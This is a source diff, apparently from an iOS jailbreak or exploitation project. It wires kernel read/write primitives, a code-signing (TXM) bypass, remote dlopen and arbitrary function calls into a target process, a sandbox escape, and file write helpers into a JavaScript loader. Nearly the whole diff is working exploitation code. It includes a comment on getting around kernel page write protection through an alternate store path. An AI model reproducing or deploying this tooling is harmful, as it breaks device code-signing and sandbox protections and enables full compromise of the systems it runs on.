@@ -8,6 +8,9 @@
 #import "RepoTweaks.h"
 #import "remote_objc.h"
 #import "../TaskRop/RemoteCall.h"
+#import "../kexploit/terminus_backend.h"
+#import "../kexploit/terminus_sbx.h"
+#import "../utils/sandbox.h"
 #import "../SettingsViewController.h"
 #import <stdio.h>
 #import <unistd.h>
@@ -19,6 +22,8 @@
 
 
 extern uint64_t r_nsstr_retained(const char *str);
+extern int check_sandbox_var_rw(void);
+extern int krw_kwrite64_exact_blocked(uint64_t address, uint64_t value);
 
 
 // ==========================================
@@ -33,6 +38,154 @@ static uint64_t js_to_uint64(JSValue *val) {
 
 static NSString* uint64_to_js(uint64_t val) {
     return [NSString stringWithFormat:@"0x%llx", val];
+}
+
+// ==========================================
+// 1b: Kernel R/W bridge for local JS experiments
+// ==========================================
+
+static bool ql_is_kernel_ptr(uint64_t value) {
+    return value >= 0xffff000000000000ULL;
+}
+
+static bool ql_kread(uint64_t address, void *output, size_t size) {
+    if (!ql_is_kernel_ptr(address)) return false;
+    return terminus_backend_read(address, output, size) == 0;
+}
+
+static uint64_t ql_kread64(uint64_t address) {
+    uint64_t value = 0;
+    if (!ql_kread(address, &value, sizeof(value))) return 0;
+    return value;
+}
+
+static uint64_t ql_proc_for_pid(pid_t pid) {
+    uint64_t allproc = terminus_backend_allproc();
+    uint64_t proc = allproc ? ql_kread64(allproc) : 0;
+    for (int i = 0; ql_is_kernel_ptr(proc) && i < 4096; i++) {
+        uint32_t found = 0;
+        if (!ql_kread(proc + 0x60, &found, sizeof(found))) return 0;
+        if (found == (uint32_t)pid) return proc;
+        uint64_t next = ql_kread64(proc);
+        if (!ql_is_kernel_ptr(next) || next == proc) break;
+        proc = next;
+    }
+    return 0;
+}
+
+static uint64_t ql_proc_for_name(const char *name) {
+    if (!name || !name[0]) return 0;
+    uint64_t allproc = terminus_backend_allproc();
+    uint64_t proc = allproc ? ql_kread64(allproc) : 0;
+    for (int i = 0; ql_is_kernel_ptr(proc) && i < 4096; i++) {
+        char comm[17] = {0};
+        if (!ql_kread(proc + 0x55c, comm, sizeof(comm) - 1)) return 0;
+        if (strncmp(comm, name, sizeof(comm) - 1) == 0) return proc;
+        uint64_t next = ql_kread64(proc);
+        if (!ql_is_kernel_ptr(next) || next == proc) break;
+        proc = next;
+    }
+    return 0;
+}
+
+static NSString *ql_txm_set_allows_invalid_for_proc(uint64_t proc, const char *label, bool enable) {
+    if (!ql_is_kernel_ptr(proc)) {
+        return [NSString stringWithFormat:@"txm: %s proc=0x0 (not found)", label];
+    }
+    uint32_t pid = 0;
+    (void)ql_kread(proc + 0x60, &pid, sizeof(pid));
+    uint64_t task = proc + 0x768;
+    uint64_t map = ql_kread64(task + 0x28);
+    uint64_t pmap = ql_is_kernel_ptr(map) ? ql_kread64(map + 0x58) : 0;
+    uint64_t txm = ql_is_kernel_ptr(pmap) ? ql_kread64(pmap + 0x88) : 0;
+    if (!ql_is_kernel_ptr(map) || !ql_is_kernel_ptr(pmap) || !ql_is_kernel_ptr(txm)) {
+        return [NSString stringWithFormat:@"txm: %s pid=%u proc=0x%llx map=0x%llx pmap=0x%llx txm=0x%llx (bad chain)",
+                label, pid, (unsigned long long)proc, (unsigned long long)map,
+                (unsigned long long)pmap, (unsigned long long)txm];
+    }
+    uint8_t before = 0;
+    if (!ql_kread(txm + 0x30, &before, 1)) {
+        return [NSString stringWithFormat:@"txm: %s pid=%u proc=0x%llx task=0x%llx map=0x%llx pmap=0x%llx txm=0x%llx read failed",
+                label, pid, (unsigned long long)proc, (unsigned long long)task,
+                (unsigned long long)map, (unsigned long long)pmap,
+                (unsigned long long)txm];
+    }
+    uint8_t after = before;
+    if (enable && before != 1) {
+        uint8_t one = 1;
+        if (terminus_backend_write(txm + 0x30, &one, 1) != 0 ||
+            !ql_kread(txm + 0x30, &after, 1)) {
+            return [NSString stringWithFormat:@"txm: %s pid=%u proc=0x%llx task=0x%llx map=0x%llx pmap=0x%llx txm=0x%llx before=%u write failed",
+                    label, pid, (unsigned long long)proc, (unsigned long long)task,
+                    (unsigned long long)map, (unsigned long long)pmap,
+                    (unsigned long long)txm, before];
+        }
+    }
+    return [NSString stringWithFormat:@"txm: %s pid=%u proc=0x%llx task=0x%llx map=0x%llx pmap=0x%llx txm=0x%llx before=%u after=%u",
+            label, pid, (unsigned long long)proc, (unsigned long long)task,
+            (unsigned long long)map, (unsigned long long)pmap,
+            (unsigned long long)txm, before, after];
+}
+
+static NSString *ql_txm_set_allows_invalid(pid_t pid, bool enable) {
+    char label[32];
+    snprintf(label, sizeof(label), "pid=%d", pid);
+    return ql_txm_set_allows_invalid_for_proc(ql_proc_for_pid(pid), label, enable);
+}
+
+static NSString *ql_remote_cstr(uint64_t ptr) {
+    if (!ptr) return @"(null)";
+    char buf[512] = {0};
+    if (!remote_read_string(ptr, buf, sizeof(buf))) return @"(unreadable)";
+    return [NSString stringWithUTF8String:buf] ?: @"(bad utf8)";
+}
+
+static NSString *ql_remote_dlopen(NSString *path, uint32_t flags) {
+    if (![path isKindOfClass:NSString.class] || path.length == 0) return @"dlopen: bad path";
+    uint64_t p = r_alloc_str(path.UTF8String);
+    if (!p) return @"dlopen: remote alloc failed";
+    uint64_t h = r_dlsym_call(R_TIMEOUT, "dlopen", p, flags, 0, 0, 0, 0, 0, 0);
+    bool ok = r_last_call_ok();
+    r_free(p);
+    if (h) {
+        return [NSString stringWithFormat:@"dlopen ok handle=0x%llx call_ok=%d path=%@",
+                (unsigned long long)h, ok ? 1 : 0, path];
+    }
+    uint64_t err = r_dlsym_call(R_TIMEOUT, "dlerror", 0, 0, 0, 0, 0, 0, 0, 0);
+    return [NSString stringWithFormat:@"dlopen FAILED handle=0x%llx call_ok=%d err=%@ path=%@",
+            (unsigned long long)h, ok ? 1 : 0, ql_remote_cstr(err), path];
+}
+
+static NSString *ql_txm_set_allows_invalid_named(const char *name, bool enable) {
+    char label[64];
+    snprintf(label, sizeof(label), "%s", name ?: "(null)");
+    return ql_txm_set_allows_invalid_for_proc(ql_proc_for_name(name), label, enable);
+}
+
+// Write one byte through Terminus's ANE exact store instead of the CPU/socket
+// virtual-memory store. On iOS 27 A15 the TXMAddressSpace object is readable
+// but its page is not writable by an ordinary kernel store (that faults in
+// __hib_text / "kernel physical aperture"); the ANE exact path may bypass it.
+static NSString *ql_krw_write8_ane(uint64_t address, uint8_t byte) {
+    if (!ql_is_kernel_ptr(address)) return @"ane_write8: bad address";
+    uint64_t aligned = address & ~7ULL;
+    unsigned shift = (unsigned)((address & 7ULL) * 8ULL);
+    uint64_t old = 0;
+    if (!ql_kread(aligned, &old, sizeof(old))) {
+        return [NSString stringWithFormat:@"ane_write8: read 0x%llx failed",
+                (unsigned long long)aligned];
+    }
+    uint64_t mask = 0xffULL << shift;
+    uint64_t value = (old & ~mask) | ((uint64_t)byte << shift);
+    int rc = krw_kwrite64_exact_blocked(aligned, value);
+    usleep(200000);
+    uint64_t back = 0;
+    int rr = terminus_backend_read(aligned, &back, sizeof(back));
+    return [NSString stringWithFormat:
+            @"ane_write8 addr=0x%llx aligned=0x%llx old=0x%llx new=0x%llx rc=%d readback_rc=%d back=0x%llx",
+            (unsigned long long)address, (unsigned long long)aligned,
+            (unsigned long long)old, (unsigned long long)value, rc, rr,
+            (unsigned long long)back];
 }
 
 static NSMutableDictionary *quickloader_string_values_dictionary(id raw) {
@@ -719,6 +872,146 @@ bool quickloader_run_js_string(NSString *jsCode) {
             if (!str) return uint64_to_js(0);
             uint64_t ptr = r_nsstr_retained([str UTF8String]);
             return uint64_to_js(ptr);
+        };
+
+        context[@"krw_ready"] = ^NSNumber*(void) {
+            if (!quickloader_generation_is_active(runGeneration)) return @(NO);
+            return @(terminus_backend_is_ready());
+        };
+
+        context[@"krw_read64"] = ^NSString*(JSValue *addressValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"";
+            uint64_t address = js_to_uint64(addressValue);
+            if (!ql_is_kernel_ptr(address)) return @"";
+            uint64_t value = 0;
+            if (!ql_kread(address, &value, sizeof(value))) return @"";
+            return uint64_to_js(value);
+        };
+
+        context[@"krw_write8"] = ^NSNumber*(JSValue *addressValue, JSValue *byteValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @(NO);
+            uint64_t address = js_to_uint64(addressValue);
+            if (!ql_is_kernel_ptr(address)) return @(NO);
+            uint8_t byte = (uint8_t)[byteValue toUInt32];
+            return @(terminus_backend_write(address, &byte, sizeof(byte)) == 0);
+        };
+
+        context[@"krw_write8_ane"] = ^NSString*(JSValue *addressValue, JSValue *byteValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"inactive";
+            uint64_t address = js_to_uint64(addressValue);
+            if (!ql_is_kernel_ptr(address)) return @"ane_write8: not kernel";
+            uint8_t byte = (uint8_t)[byteValue toUInt32];
+            NSString *result = ql_krw_write8_ane(address, byte);
+            log_user("[JS] %s\n", result.UTF8String);
+            return result;
+        };
+
+        context[@"txm_set_allows_invalid"] = ^NSString*(JSValue *pidValue, JSValue *enableValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"";
+            NSString *result = ql_txm_set_allows_invalid((pid_t)[pidValue toInt32],
+                                                         [enableValue toBool]);
+            log_user("[JS] %s\n", result.UTF8String);
+            return result;
+        };
+
+        context[@"txm_set_allows_invalid_name"] = ^NSString*(NSString *name, JSValue *enableValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"";
+            NSString *result = ql_txm_set_allows_invalid_named(name.UTF8String,
+                                                               [enableValue toBool]);
+            log_user("[JS] %s\n", result.UTF8String);
+            return result;
+        };
+
+        context[@"r_dlopen"] = ^NSString*(NSString *path, JSValue *flagsValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"";
+            uint32_t flags = flagsValue ? (uint32_t)[flagsValue toUInt32] : 2;
+            NSString *result = ql_remote_dlopen(path, flags);
+            log_user("[JS] %s\n", result.UTF8String);
+            return result;
+        };
+
+        // Generic remote helpers for debugging experiments:
+        //   r_dlsym_call("mmap", a0..a5) -> dlsym(RTLD_DEFAULT, name) in the
+        //   target and invoke it with up to 6 arguments.
+        //   r_call_addr(addr, a0..a5) -> invoke an arbitrary target user VA
+        //   with up to 6 arguments (non-shared-cache VAs are passed through
+        //   untranslated by RCDuoTranslateSharedCacheAddress).
+        context[@"r_dlsym_call"] = ^NSString*(void) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"0x0";
+            NSArray *args = [JSContext currentArguments];
+            if (args.count < 1) return @"0x0";
+            NSString *name = [args[0] toString];
+            if (![name isKindOfClass:NSString.class] || name.length == 0) return @"0x0";
+            uint64_t a[6] = {0};
+            for (NSUInteger i = 0; i < 6 && i + 1 < args.count; i++) {
+                a[i] = js_to_uint64(args[i + 1]);
+            }
+            uint64_t res = r_dlsym_call(R_TIMEOUT, name.UTF8String,
+                                        a[0], a[1], a[2], a[3], a[4], a[5], 0, 0);
+            return uint64_to_js(res);
+        };
+
+        context[@"r_call_addr"] = ^NSString*(void) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"0x0";
+            NSArray *args = [JSContext currentArguments];
+            if (args.count < 1) return @"0x0";
+            uint64_t addr = js_to_uint64(args[0]);
+            if (addr == 0) return @"0x0";
+            uint64_t a[6] = {0};
+            for (NSUInteger i = 0; i < 6 && i + 1 < args.count; i++) {
+                a[i] = js_to_uint64(args[i + 1]);
+            }
+            uint64_t res = do_remote_call_stable_addr(R_TIMEOUT, addr, "js-addr",
+                                                      a[0], a[1], a[2], a[3],
+                                                      a[4], a[5], 0, 0);
+            return uint64_to_js(res);
+        };
+
+        context[@"sbx_escape"] = ^NSNumber*(void) {
+            if (!quickloader_generation_is_active(runGeneration)) return @(NO);
+            NSString *sbxErr = nil;
+            bool escaped = terminus_sbx_escape(&sbxErr);
+            int rc = check_sandbox_var_rw();
+            log_user("[JS] sbx_escape escaped=%d check=%d err=%s\n",
+                     escaped ? 1 : 0, rc, sbxErr.UTF8String ?: "");
+            return @(escaped && rc == 0);
+        };
+
+        context[@"cy_documents_path"] = ^NSString*(void) {
+            NSString *path = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+            return path ?: @"";
+        };
+
+        context[@"fs_copy"] = ^NSString*(NSString *src, NSString *dst) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"inactive";
+            if (![src isKindOfClass:NSString.class] || ![dst isKindOfClass:NSString.class] ||
+                src.length == 0 || dst.length == 0) return @"bad args";
+            NSFileManager *fm = [NSFileManager defaultManager];
+            NSError *err = nil;
+            [fm removeItemAtPath:dst error:nil];
+            [fm createDirectoryAtPath:[dst stringByDeletingLastPathComponent]
+              withIntermediateDirectories:YES
+                               attributes:nil
+                                    error:nil];
+            if (![fm copyItemAtPath:src toPath:dst error:&err]) {
+                return [NSString stringWithFormat:@"copy failed: %@", err.localizedDescription ?: @"?"];
+            }
+            return @"ok";
+        };
+
+        context[@"fs_write"] = ^NSString*(NSString *path, NSString *text) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"inactive";
+            if (![path isKindOfClass:NSString.class] || ![text isKindOfClass:NSString.class] ||
+                path.length == 0) return @"bad args";
+            NSError *err = nil;
+            [[NSFileManager defaultManager] createDirectoryAtPath:[path stringByDeletingLastPathComponent]
+                                      withIntermediateDirectories:YES
+                                                       attributes:nil
+                                                            error:nil];
+            if (![text writeToFile:path atomically:YES encoding:NSUTF8StringEncoding error:&err]) {
+                return [NSString stringWithFormat:@"write failed: %@", err.localizedDescription ?: @"?"];
+            }
+            return @"ok";
         };
 
         log_user("[JS Engine] Executing user script...\n");
